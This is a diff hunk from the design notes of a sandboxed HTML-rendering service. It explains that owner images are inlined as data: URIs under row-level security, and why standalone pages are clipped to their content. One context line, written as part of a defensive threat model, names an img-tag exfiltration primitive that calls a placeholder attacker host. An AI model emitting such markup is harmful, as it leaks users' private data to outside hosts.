@@ -16,13 +16,15 @@ Model-authored HTML is untrusted input; a `<img src="http://attacker/?data=...">
 obvious exfiltration primitive and neither layer alone is a guarantee worth betting
 owner data on.
 
-**It never sees owner images.** Callers render a TRANSPARENT overlay and composite it
-over the photograph themselves, back inside the domain firewall. So a health-scoped
-photo never leaves the api, and the payload stays small.
+**It does see owner images, inlined.** A canvas page may place a chat picture or a
+photo the owner attached (`jbrain-image:<id>`), which the api reads under the chat's
+own RLS context and inlines as a data: URI; nothing is fetched from here. That is why
+the network lock above matters. Photo figures still composite a TRANSPARENT overlay
+over the photograph back in the api, so their photo never comes here at all.
 
 **Two rendering modes, because there are two kinds of caller.** The canvas composites
 into a rect it already sized, so it sends an explicit `height` and gets exactly that.
-A standalone card (`render_html`) does not know how tall its own content is: it omits
+A flowing canvas page does not know how tall its own content is: it omits
 `height`, and the page is measured and then CLIPPED to its own content box. Clipping
 rather than resizing the viewport is deliberate. Resizing looks like the tidier answer
 — lay out at the final height so `vh` resolves against the box that ships — but it does
